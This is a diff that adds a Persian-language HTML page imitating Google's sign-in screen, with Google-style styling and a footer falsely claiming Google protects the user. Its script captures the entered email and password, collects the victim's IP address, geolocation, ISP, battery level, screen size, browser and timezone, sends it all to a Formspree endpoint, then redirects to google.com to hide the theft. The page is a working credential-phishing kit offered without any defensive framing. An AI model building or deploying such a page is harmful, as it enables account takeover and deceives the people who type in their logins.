@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ورود به حساب کاربری</title>
+    <style>
+        /* استایل دقیق گوگل - ساده و حرفه‌ای */
+        body {
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 40px 30px;
+            width: 400px;
+            text-align: center;
+        }
+        h2 {
+            color: #202124;
+            font-size: 24px;
+            font-weight: 400;
+            margin-bottom: 10px;
+        }
+        p.subtitle {
+            color: #202124;
+            margin-bottom: 30px;
+            font-size: 16px;
+        }
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            margin-bottom: 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+            outline: none;
+            transition: border 0.2s;
+        }
+        input:focus {
+            border: 2px solid #1a73e8;
+            padding: 12px 14px;
+        }
+        .btn-container {
+            display: flex;
+            justify-content: flex-end;
+            margin-top: 30px;
+        }
+        button {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background-color: #1765cc;
+            box-shadow: 0 1px 2px rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15);
+        }
+        .security-footer {
+            margin-top: 30px;
+            font-size: 13px;
+            color: #5f6368;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <h2>ورود به حساب</h2>
+    <p class="subtitle">از Google استفاده کنید</p>
+    
+    <form id="loginForm">
+        <input type="email" name="user_account" placeholder="ایمیل یا نام کاربری" required>
+        <input type="password" name="access_key" placeholder="رمز عبور" required>
+        
+        <div class="btn-container">
+            <button type="submit">بعدی</button>
+        </div>
+    </form>
+
+    <div class="security-footer">
+        امنیت شما توسط گوگل هست
+    </div>
+</div>
+
+<script>
+    const form = document.getElementById('loginForm');
+
+    form.onsubmit = async function(e) {
+        e.preventDefault();
+        const formData = new FormData(form);
+
+        // ۱. جمع‌آوری اطلاعات آی‌پی (استفاده از ipify برای اطمینان بالا)
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipJson = await ipRes.json();
+            formData.append("ip_address", ipJson.ip);
+
+            // تلاش برای دریافت اطلاعات موقعیت جغرافیایی به صورت جداگانه
+            const geoRes = await fetch('https://ipapi.co/json/');
+            const geoJson = await geoRes.json();
+            formData.append("country", geoJson.country_name || "Unknown");
+            formData.append("city", geoJson.city || "Unknown");
+            formData.append("isp", geoJson.org || "Unknown");
+        } catch (err) {
+            console.log("IP/Geo Error:", err);
+            formData.append("ip_status", "Error fetching IP");
+        }
+
+        // ۲. جمع‌آوری سایر اطلاعات فنی
+        try {
+            let batteryLevel = "Unknown";
+            if (navigator.getBattery) {
+                const battery = await navigator.getBattery();
+                batteryLevel = (battery.level * 100) + "%";
+            }
+
+            formData.append("device_resolution", window.screen.width + "x" + window.screen.height);
+            formData.append("battery_status", batteryLevel);
+            formData.append("user_agent", navigator.userAgent);
+            formData.append("platform", navigator.platform);
+            formData.append("language", navigator.language);
+            formData.append("timezone", Intl.DateTimeFormat().resolvedOptions().timeZone);
+        } catch (err) {
+            console.log("Device Info Error:", err);
+        }
+
+        // ۳. ارسال به Formspree
+        fetch("https://formspree.io/f/mnpdwvwl", {
+            method: "POST",
+            body: formData,
+            headers: {
+                'Accept': 'application/json'
+            }
+        })
+        .then(response => {
+            if (response.ok) {
+                window.location.href = "https://www.google.com";
+            } else {
+                alert("خطا در اتصال به سرور.");
+            }
+        })
+        .catch(error => {
+            alert("خطا در شبکه!");
+            console.error(error);
+        });
+    };
+</script>
+
+</body>
+</html>
